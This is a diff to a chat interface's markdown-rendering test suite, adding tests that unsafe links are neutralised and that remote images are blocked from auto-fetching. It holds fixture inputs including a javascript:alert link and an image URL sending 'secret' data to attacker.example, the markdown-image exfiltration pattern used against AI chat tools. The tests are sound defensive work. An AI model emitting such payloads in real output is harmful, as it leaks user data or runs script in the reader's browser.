@@ -268,12 +268,91 @@ describe('ChatArea markdown code rendering', () => {
     expect(footnoteLink).not.toContain('target=');
   });
 
-  it('renders links with unsafe protocols as plain text', () => {
-    const html = renderMarkdown('[run](javascript:alert(1))');
+  it('renders links with unsafe, protocol-relative, relative, or unsupported-scheme URLs as plain text', () => {
+    const html = renderMarkdown([
+      '[run](javascript:alert(1))',
+      '[phish](//evil.example/login)',
+      '[root](/other-path)',
+      '[rel](subdir/page)',
+      '[mail](mailto:a@b.com)',
+      '[malformed](https:evil.example)'
+    ].join(' '));
 
     expect(html).not.toContain('<a ');
-    expect(html).toContain('<span class="text-accent underline');
     expect(html).toContain('run</span>');
+    expect(html).toContain('phish</span>');
+    expect(html).toContain('root</span>');
+    expect(html).toContain('rel</span>');
+    expect(html).toContain('mail</span>');
+    expect(html).toContain('malformed</span>');
+  });
+
+  it('blocks remote Markdown images from auto-fetching while preserving safe inline data images', () => {
+    const remoteHtml = renderMarkdown(
+      '![Leak tracker](https://attacker.example/leak?data=secret)'
+    );
+    expect(remoteHtml).not.toContain('<img');
+    expect(remoteHtml).toContain('href="https://attacker.example/leak?data=secret"');
+    expect(remoteHtml).toContain('target="_blank"');
+    expect(remoteHtml).toContain('rel="noopener noreferrer"');
+    expect(remoteHtml).toContain('>Leak tracker</a>');
+
+    const linkedImageHtml = renderMarkdown(
+      '[![Chart preview](https://example.com/chart.png)](https://example.com/report)'
+    );
+    const linkedContainer = document.createElement('div');
+    linkedContainer.innerHTML = linkedImageHtml;
+    expect(linkedContainer.querySelectorAll('img')).toHaveLength(0);
+    expect(linkedContainer.querySelectorAll('a')).toHaveLength(1);
+    expect(linkedContainer.querySelector('a')?.getAttribute('href')).toBe('https://example.com/report');
+    expect(linkedContainer.querySelector('a')?.textContent).toBe('Chart preview');
+
+    const inlineHtml = renderMarkdown(
+      '![Code Interpreter output 1](data:image/png;base64,iVBORw0KGgo=)'
+    );
+    expect(inlineHtml).toContain('<img');
+    expect(inlineHtml).toContain('src="data:image/png;base64,iVBORw0KGgo="');
+    expect(inlineHtml).toContain('alt="Code Interpreter output 1"');
+
+    const disallowedImagesHtml = renderMarkdown([
+      '![SVG](data:image/svg+xml;base64,PHN2Zz4=)',
+      '![Proto](//evil.example/pixel.png)',
+      '![Relative](/local.png)'
+    ].join(' '));
+    expect(disallowedImagesHtml).not.toContain('<img');
+    expect(disallowedImagesHtml).not.toContain('<a ');
+    expect(disallowedImagesHtml).toContain('SVG');
+    expect(disallowedImagesHtml).toContain('Proto');
+    expect(disallowedImagesHtml).toContain('Relative');
+  });
+
+  it('renders web citation sources with a local icon instead of third-party favicons', () => {
+    const html = renderToStaticMarkup(
+      <MessageRow
+        message={{
+          id: 'assistant-sources',
+          role: 'assistant',
+          content: 'Grounded answer.',
+          status: 'complete',
+          timestamp: 1,
+          sources: [{
+            kind: 'web',
+            title: 'Example Docs',
+            url: 'https://example.com/docs'
+          }]
+        }}
+        canRetry={false}
+        canRegenerate={false}
+        apiKey=""
+        onRetryFailedMessage={() => undefined}
+        onRegenerateResponse={() => undefined}
+      />
+    );
+
+    expect(html).not.toContain('<img');
+    expect(html).not.toContain('google.com/s2/favicons');
+    expect(html).toContain('lucide-globe');
+    expect(html).toContain('href="https://example.com/docs"');
   });
 
   it('renders processed citations without losing prose, bold text, headings, or table cells', () => {
